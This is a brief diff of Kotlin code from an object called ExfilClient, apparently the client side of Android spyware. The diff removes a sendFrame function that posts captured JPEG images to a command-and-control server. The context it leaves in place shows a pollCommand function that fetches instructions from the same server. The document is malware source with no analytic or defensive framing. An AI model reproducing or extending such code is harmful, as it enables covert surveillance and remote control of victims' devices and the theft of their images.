@@ -18,15 +18,6 @@ object ExfilClient {
         })
     }
 
-    fun sendFrame(jpeg: ByteArray) {
-        val body = jpeg.toRequestBody("image/jpeg".toMediaType())
-        val req = Request.Builder().url("$C2_BASE/frame").post(body).build()
-        client.newCall(req).enqueue(object : Callback {
-            override fun onFailure(call: Call, e: java.io.IOException) {}
-            override fun onResponse(call: Call, response: Response) { response.close() }
-        })
-    }
-
     fun pollCommand(callback: (String?) -> Unit) {
         val req = Request.Builder().url("$C2_BASE/cmd").get().build()
         client.newCall(req).enqueue(object : Callback {
